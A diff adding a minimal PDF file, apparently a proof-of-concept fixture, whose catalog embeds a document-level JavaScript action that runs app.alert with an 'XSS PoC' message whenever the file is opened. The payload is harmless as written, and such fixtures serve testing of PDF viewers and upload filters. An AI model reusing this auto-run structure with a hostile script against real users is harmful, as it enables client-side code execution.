@@ -1,0 +1,51 @@
+%PDF-1.7
+%ÂµÂ¶
+
+1 0 obj
+<</Type/Catalog/Pages 2 0 R/Names<</JavaScript<</Names[(XSS_PoC)7 0 R]>>>>>>
+endobj
+
+2 0 obj
+<</Type/Pages/Count 1/Kids[4 0 R]>>
+endobj
+
+3 0 obj
+<</Font<</helv 5 0 R>>>>
+endobj
+
+4 0 obj
+<</Type/Page/MediaBox[0 0 595 842]/Rotate 0/Resources 3 0 R/Parent 2 0 R/Contents[6 0 R]>>
+endobj
+
+5 0 obj
+<</Type/Font/Subtype/Type1/BaseFont/Helvetica/Encoding/WinAnsiEncoding>>
+endobj
+
+6 0 obj
+<</Length 121/Filter/FlateDecode>>
+stream
+xÚ‹;
+ADó>EßÀşÕˆÁ‚‰™0™»‹&ßv© àÕ+úĞ<¨±TCo:<××—[ã±ñíâî©SXXµgÀàÙsM¨è¢âQdÊšŒô2­Újù3Gß=ƒíË¥Ö~º]éÕ×‹
+endstream
+endobj
+
+7 0 obj
+<</S/JavaScript/JS(app.alert\("XSS PoC - JavaScript executed inside PDF"\);)>>
+endobj
+
+xref
+0 8
+0000000000 65535 f 
+0000000016 00000 n 
+0000000109 00000 n 
+0000000161 00000 n 
+0000000202 00000 n 
+0000000309 00000 n 
+0000000398 00000 n 
+0000000588 00000 n 
+
+trailer
+<</Size 8/Root 1 0 R/ID[<C3BB0014C29CC2B6C2AAC28BC3B27863><71A032009751ABA1580D74B0D831BC32>]>>
+startxref
+683
+%%EOF
